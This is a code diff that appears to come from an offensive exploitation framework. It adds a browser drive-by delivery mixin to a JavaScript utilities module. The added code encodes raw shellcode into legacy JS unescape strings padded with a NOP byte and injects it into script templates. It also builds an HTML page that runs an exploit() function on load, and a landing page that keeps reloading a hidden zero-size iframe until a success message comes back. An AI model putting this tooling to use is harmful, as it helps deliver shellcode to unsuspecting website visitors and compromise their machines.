@@ -3,6 +3,7 @@
 
 import json
 
+from core.framework.base_module import BaseModule
 from core.utils.paths import read_core_text
 
 
@@ -18,6 +19,127 @@ def load_generic_lib() -> str:
 def js_string(value: str) -> str:
     """Return a JS-safe quoted string using JSON encoding."""
     return json.dumps(value if value is not None else "")
+
+
+class Js_exploit_delivery(BaseModule):
+    """
+    Mixin for browser drive-by HTML/JS pages (shellcode encoding, landing iframes).
+
+    Example::
+
+        class Module(Exploit, Browser_driveby, Js_exploit_delivery):
+            def run(self):
+                blob = self.shellcode_to_js_unescape(sc)
+    """
+
+    @staticmethod
+    def shellcode_to_js_unescape(shellcode: bytes) -> str:
+        """Encode raw shellcode for legacy ``unescape('\\\\u00..')`` JS stubs."""
+        data = bytes(shellcode or b"")
+        out = "".join(f"\\u{b:02x}" for b in data)
+        if len(data) % 2:
+            out += "\\u90"
+        return out
+
+    @staticmethod
+    def inject_js_template(
+        template: str,
+        placeholder: str,
+        value: str,
+        *,
+        quote_escape: bool = True,
+    ) -> str:
+        """Replace a marker inside a JS source template (e.g. shellcode blob)."""
+        safe = value.replace('"', '\\"') if quote_escape else value
+        return template.replace(placeholder, safe)
+
+    @staticmethod
+    def html_script_document(script: str, *, onload: str | None = "exploit()") -> str:
+        """Minimal HTML wrapper that runs *script* in-page."""
+        attr = f' onload="{onload}"' if onload else ""
+        return (
+            "<html><head><script>\n"
+            f"{script}\n"
+            f"</script></head><body{attr}></body></html>"
+        )
+
+    @staticmethod
+    def html_hidden_iframe_reloader(
+        iframe_src: str,
+        *,
+        success_message_substr: str = "SUCCESS",
+        first_delay_ms: int = 1000,
+        interval_ms: int = 15000,
+    ) -> str:
+        """Landing page that reloads a hidden iframe until postMessage reports success."""
+        src_js = js_string(iframe_src.lstrip("/"))
+        token_js = js_string(success_message_substr)
+        return f"""<html>
+    <head>
+        <script>
+            function iter() {{
+                let iframe = null;
+                try {{
+                    iframe = document.getElementById('myframe');
+                    document.body.removeChild(iframe);
+                }} catch (e) {{}}
+
+                iframe = document.createElement('iframe');
+                iframe.src = {src_js};
+                iframe.id = 'myframe';
+                iframe.style = "width:0; height:0; border:0; border:none; visibility=hidden";
+                document.body.appendChild(iframe);
+            }}
+
+            function brute() {{
+                window.setTimeout(iter, {int(first_delay_ms)});
+                let interval = window.setInterval(iter, {int(interval_ms)});
+
+                window.onmessage = function(e) {{
+                    if (e.data.includes({token_js})) {{
+                        window.clearInterval(interval);
+                    }}
+                }}
+            }}
+        </script>
+    </head>
+    <body onload="brute()"></body>
+</html>"""
+
+
+def shellcode_to_js_unescape(shellcode: bytes) -> str:
+    return Js_exploit_delivery.shellcode_to_js_unescape(shellcode)
+
+
+def inject_js_template(
+    template: str,
+    placeholder: str,
+    value: str,
+    *,
+    quote_escape: bool = True,
+) -> str:
+    return Js_exploit_delivery.inject_js_template(
+        template, placeholder, value, quote_escape=quote_escape
+    )
+
+
+def html_script_document(script: str, *, onload: str | None = "exploit()") -> str:
+    return Js_exploit_delivery.html_script_document(script, onload=onload)
+
+
+def html_hidden_iframe_reloader(
+    iframe_src: str,
+    *,
+    success_message_substr: str = "SUCCESS",
+    first_delay_ms: int = 1000,
+    interval_ms: int = 15000,
+) -> str:
+    return Js_exploit_delivery.html_hidden_iframe_reloader(
+        iframe_src,
+        success_message_substr=success_message_substr,
+        first_delay_ms=first_delay_ms,
+        interval_ms=interval_ms,
+    )
 
 
 def wrap_iife(body: str, use_strict: bool = True) -> str:
